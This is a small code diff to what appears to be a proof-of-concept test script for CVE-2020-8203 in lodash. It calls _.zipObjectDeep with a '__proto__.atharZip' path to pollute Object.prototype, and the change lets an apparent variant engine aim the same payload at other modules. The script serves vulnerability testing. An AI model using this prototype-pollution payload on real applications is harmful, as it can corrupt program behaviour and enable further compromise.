@@ -1,7 +1,10 @@
 // CVE-2020-8203: path strings reaching Object.prototype through _.zipObjectDeep.
 const path = require("path");
 const root = process.env.ATHAR_TARGET;
-const _ = require(path.join(root, "lodash.js"));
+// ATHAR_ENTRY lets the variant engine point the same payload at a candidate module.
+const entry = process.env.ATHAR_ENTRY || null;
+void entry;
+const _ = require(path.resolve(root, process.env.ATHAR_ENTRY || "lodash.js"));
 
 delete Object.prototype.atharZip;
 _.zipObjectDeep(["__proto__.atharZip"], ["yes"]);
